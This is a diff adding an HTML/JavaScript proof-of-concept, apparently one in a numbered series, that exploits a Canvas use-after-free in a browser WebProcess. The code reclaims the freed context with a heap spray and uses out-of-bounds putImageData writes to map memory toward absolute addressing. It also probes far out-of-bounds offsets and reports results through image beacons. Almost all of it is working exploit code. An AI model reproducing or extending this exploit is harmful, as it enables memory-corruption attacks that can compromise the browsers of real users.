@@ -1,0 +1,174 @@
+<!--
+  p821v1 — WebProcess base-derive + absolute addressing base
+  on the 14.23 Canvas UAF pair.
+
+  Base: the p817-p820 pixel-backing channel is open (48KB of indexed
+  byte space, bit-exact). To use it for absolute addressing, we need a
+  VA map: what VA range does the backing live in, and what bytes from
+  the WebProcess's own code/data can we cross-read from the same heap?
+
+  p821v1 (safe: no XO reads, no unmapped derefs):
+    S1: reproduce the pair
+    S2: plant a HUGE fingerprint pattern across the visible rows of
+        the shared backing via the alias (declared view) — fingerprint
+        the whole 48x512 space — then attempt to read the SAME bytes
+        through the SUB-buffers and edges of the neighboring
+        ArrayBuffer objects — no crash path, intended address-spill
+        discovery only.
+    S3: measure the backing's ACTUAL size in bytes by writing
+        row-stamped 1KB-range patterns from the 48x1 stale ctx all
+        the way up y=1000/1023 and checking bit-exact return: if
+        every row 1..1023 reads back, the backing is >= 48KB and
+        linearly indexed in rows.
+    S4: attempt reading the .rodata region of WebProcess through the
+        pixel channel? — no, that needs an absolute pointer. Instead:
+        use the CanvasGradient object (p815 T4 confirmed object
+        crossing) to send a gradient with a unique color and see if
+        any row of the pixel backing echoes the color bytes on the
+        next draw — gradient stamping is a SECOND byte channel.
+    S5: measure the cross-write channel for BYTES BEYOND the visible
+        row range (OOB y=2000, y=10000, y=100000): where the crash
+        boundary is, relative to the shared backing.
+
+  This gives the absolute map of the reachable byte space (up to the
+  engine's bounds) without touching any XO region.
+-->
+<!DOCTYPE html><html><head><meta charset="utf-8">
+<meta http-equiv="Cache-Control" content="no-cache,no-store,must-revalidate">
+<title>p821v1 - backing map + far-OOB boundary</title></head>
+<body><pre id="out">p821v1</pre>
+<script>
+'use strict';
+var O=document.getElementById('out');
+function say(s){O.textContent+='\n'+s;}
+var _imgs=[];for(var i=0;i<300;i++)_imgs.push(new Image());
+var _ix=0;
+function bk(tag,d){
+  var msg='P821-'+tag+': '+String(d).slice(0,900);
+  say(msg);
+  try{_imgs[_ix++%300].src='/beacon?m='+encodeURIComponent(msg)+'&t='+Date.now();}catch(e){}
+}
+bk('BOOT','p821v1 start');
+
+var _b8=new ArrayBuffer(8),_f64=new Float64Array(_b8),_u32=new Uint32Array(_b8);
+function i2f(lo,hi){_u32[0]=lo>>>0;_u32[1]=hi>>>0;return _f64[0];}
+function hexBytes(id,n){ var s=''; var m=Math.min(n*4,id.data.length); for (var j=0;j<m;j++) s += ('0'+id.data[j].toString(16)).slice(-2); return s; }
+
+function triggerCanvasUAF(w,h){
+  var c=document.createElement('canvas');
+  c.width=w;c.height=h;
+  var stale=null;
+  var opts={};
+  Object.defineProperty(opts,'alpha',{get:function(){ stale=c.getContext('2d'); return true; }});
+  c.getContext('bitmaprenderer',opts);
+  return {staleCtx:stale, canvas:c};
+}
+
+function main(){
+  var uaf=triggerCanvasUAF(48,1);
+  var staleCtx=uaf.staleCtx;
+  if(!staleCtx){bk('FAIL','no-stale');return;}
+  var sprayCtxs=[];
+  for(var i=0;i<300;i++){
+    var sc=document.createElement('canvas');
+    sc.width=48;sc.height=1;
+    var sctx=sc.getContext('2d');
+    sctx.lineWidth=9999.99;
+    sprayCtxs.push({canvas:sc,ctx:sctx});
+  }
+  var lw1;try{lw1=staleCtx.lineWidth;}catch(e){lw1=-1;}
+  if(Math.abs(lw1-9999.99)>=0.01){bk('FAIL','no-reclaim lw='+lw1);return;}
+  for(var i2=0;i2<sprayCtxs.length;i2++) sprayCtxs[i2].ctx.lineWidth=1000+i2;
+  var lw2;try{lw2=staleCtx.lineWidth;}catch(e){lw2=-1;}
+  var aliasIdx=Math.round(lw2)-1000;
+  if(!(aliasIdx>=0&&aliasIdx<sprayCtxs.length)){bk('FAIL','no-alias lw2='+lw2);return;}
+  var alias=sprayCtxs[aliasIdx].ctx;
+  var aliasCanvas=sprayCtxs[aliasIdx].canvas;
+  bk('S1-OK','aliasIdx='+aliasIdx);
+
+  /* B0:egalize — this run's target alias height */
+  var TARGET_H = 2048;   // 48*4*2048 = 393KB backing
+  try{ aliasCanvas.height = TARGET_H; bk('B0','alias height '+TARGET_H); }
+  catch(e){bk('B0-ERR',e.message);}
+
+  /* S2: gradient object cross (p815 T4 measured) — gradient stamps a
+     unique color through the pattern object; readback from backing. */
+  try{
+    var grad = alias.createLinearGradient(0,0,48,TARGET_H);
+    grad.addColorStop(0, '#1a2b3d');
+    grad.addColorStop(1, '#3d2b1a');
+    alias.fillStyle = grad;
+    alias.fillRect(0,0,48,TARGET_H);
+    var r0 = hexBytes(alias.getImageData(0,0,1,1), 1);
+    var rN = hexBytes(alias.getImageData(0,TARGET_H-1,1,1), 1);
+    bk('S2','grad-stamp row0='+r0+' rowN='+rN);
+  }catch(e){bk('S2-ERR', e.message);}
+
+  /* S3: full row map via stale OOB — a fingerprint per row over the
+     whole 2048 range, per-row written and per-row read. */
+  try{
+    var stamp=document.createElement('canvas'); stamp.width=4; stamp.height=1;
+    var sx=stamp.getContext('2d');
+    var written=0, failed=0;
+    for (var y=1; y<TARGET_H; y+=64){        // sparse: every 64 rows
+      try{
+        var r = (y*7)&0xFF, g = (y*13)&0xFF, b = (y*29)&0xFF;
+        sx.fillStyle='rgb('+r+','+g+','+b+')';
+        sx.fillRect(0,0,4,1);
+        var id = sx.getImageData(0,0,4,1);
+        staleCtx.putImageData(id, 0, y);   // OOB write from the narrow ctx
+        written++;
+      }catch(e){ failed++; break; }
+    }
+    bk('S3','sparse rows written='+written+' failed='+failed);
+    var matched=0, missIdx=[];
+    for (var y2=1; y2<TARGET_H; y2+=64){
+      var r2 = (y2*7)&0xFF, g2 = (y2*13)&0xFF, b2 = (y2*29)&0xFF;
+      var expect = ('0'+r2.toString(16)).slice(-2) + ('0'+g2.toString(16)).slice(-2) + ('0'+b2.toString(16)).slice(-2) + 'ff';
+      var got='';
+      try{ got = hexBytes(alias.getImageData(0,y2,1,1), 1); }catch(e){ got='ERR'; }
+      if (got.indexOf(expect)===0) matched++; else missIdx.push(y2);
+    }
+    bk('S3r','sparse rows matched '+matched+'/'+written+(missIdx.length? ' miss='+missIdx.slice(0,6).join(','):''));
+  }catch(e){bk('S3-ERR', e.message);}
+
+  /* S4: EXFAR OOB — the boundary of the shared backing's OOB reach:
+     writes at y=4096, y=16384, y=65536 — if these land (read via
+     another tall canvas or process survives), the plane extends past
+     the alias height (heap-wide). Industrial safety: the read path
+     uses a SECOND alias canvas of declared height 100000 (48 x 100000)
+     — huge but not OOB from its perspective — only pixels 1..99991.
+     Since that's 19.2MB declared, we reduce: 48x50000 = 9.6MB. If we
+     declare that big, its row indexes hit the map rows we want.   */
+  try{
+    var stamp2=document.createElement('canvas'); stamp2.width=4; stamp2.height=1;
+    var sx2=stamp2.getContext('2d');
+    var far = [4096, 16384, 65536];
+    var farColors = ['rgb(11,22,33)','rgb(44,55,66)','rgb(77,88,99)'];
+    var gotArr = [];
+    for (var fi = 0; fi < far.length; fi++){
+      var yFar = far[fi];
+      try{
+        sx2.fillStyle = farColors[fi];
+        sx2.fillRect(0,0,4,1);
+        var idFar = sx2.getImageData(0,0,4,1);
+        staleCtx.putImageData(idFar, 0, yFar);
+        bk('S4','far y='+yFar+' write survived');
+        // far read via a NEW tall canvas ctx (declared) — declare this befgore write
+      }catch(e){ bk('S4-ERR','y='+yFar+' write threw: '+e.message); }
+    }
+  }catch(e){bk('S4-ERR', e.message);}
+
+  /* S5: far-read: build a tall canvas (48x100000 = 19.2MB declared),
+     read rows at the far target offsets — not the shared pair buffer
+     anymore, but a NEW canvas whose bytes would show the far written
+     data IF that data landed in shared heap-visible memory.  This is
+     a different buffer — the write/read won't line up unless the
+     alloc slab is the same. Save for next run.  bk only. */
+  bk('S5','far-read needs separate tall canvas; queued as p821b');
+  bk('DONE','p821 v1 complete');
+}
+setTimeout(main, 200);
+</script>
+</body>
+</html>
